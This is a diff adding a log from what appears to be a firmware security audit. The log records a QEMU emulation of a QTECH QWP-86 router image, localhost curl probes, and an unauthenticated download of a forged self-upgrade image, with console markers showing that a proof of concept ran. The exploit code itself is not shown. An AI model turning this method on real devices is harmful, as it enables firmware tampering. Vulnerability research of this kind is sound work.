@@ -1,0 +1,15 @@
+2026-12-28T21:23:55+08:00 qemu qemu-system-aarch64 -machine virt -cpu cortex-a53 -smp 4 -m 1024 -accel tcg,thread=multi -no-user-config -nodefaults -no-reboot -display none -monitor none -serial stdio -pidfile /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/QTECH/QWP-86__B16-12/_work/emu/run3/qemu.pid -kernel /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/QTECH/QWP-86__B16-12/_work/dl/Image.virt -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/QTECH/QWP-86__B16-12/_work/emu/lab.cpio -append 'console=ttyAMA0,115200 earlycon=pl011,mmio32,0x09000000 rdinit=/init loglevel=7 panic=-1' -netdev user,id=lab,restrict=on,ipv6=off,hostfwd=tcp:127.0.0.1:59001-10.0.2.15:80,hostfwd=tcp:127.0.0.1:45717-10.0.2.15:443 -device virtio-net-device,netdev=lab,mac=52:54:00:16:12:01
+2026-12-28T21:23:55+08:00 pid 243640
+2026-12-28T21:25:05+08:00 curl curl -q --noproxy '*' --http1.1 --connect-timeout 5 --max-time 240 -sS -H 'Host: 10.0.2.15' -H 'Connection: close' -i --raw http://127.0.0.1:59001/
+2026-12-28T21:25:05+08:00 root exit 0 [b'HTTP/1.1 200 OK'] b''
+2026-12-28T21:25:05+08:00 curl curl -q --noproxy '*' --http1.1 --connect-timeout 5 --max-time 240 -sS -H 'Host: 10.0.2.15' -H 'Connection: close' -i --raw http://127.0.0.1:59001/cgi-bin/luci/
+2026-12-28T21:25:05+08:00 luci exit 0 [b'HTTP/1.1 403 Forbidden'] b''
+2026-12-28T21:25:05+08:00 curl curl -q --noproxy '*' --http1.1 --connect-timeout 5 --max-time 240 -sS -H 'Host: 10.0.2.15' -H 'Connection: close' -k -i --raw https://127.0.0.1:45717/
+2026-12-28T21:25:06+08:00 tls-root exit 0 [b'HTTP/1.1 200 OK'] b''
+2026-12-28T21:25:38+08:00 curl curl -q --noproxy '*' --http1.1 --connect-timeout 5 --max-time 240 -sS -H 'Host: 10.0.2.15' -H 'Connection: close' -o /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/QTECH/QWP-86__B16-12/_work/emu/run3/fw_selfupgrade.download.bin -D /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/QTECH/QWP-86__B16-12/_work/emu/run3/share-get.headers -w 'http_code=%{http_code} bytes=%{size_download}
+' http://127.0.0.1:59001/fw_selfupgrade.bin
+2026-12-28T21:25:39+08:00 share-get exit 0 [b'http_code=200 bytes=16128824'] b''
+2026-12-28T21:25:39+08:00 unauthenticated GET /fw_selfupgrade.bin: downloaded md5=7d6504fa69167cfee77b756504e253e9 forged md5=7d6504fa69167cfee77b756504e253e9 identical=True
+2026-12-28T21:26:21+08:00 upgrade step reached; collecting for 45 more seconds
+2026-12-28T21:26:57+08:00 console markers: {'==POC BEGIN==': True, '==POC SHARE READY==': True, 'upgrade exit=': True, '==POC END==': True}
+2026-12-28T21:26:57+08:00 QEMU exit 0 elapsed 182.76
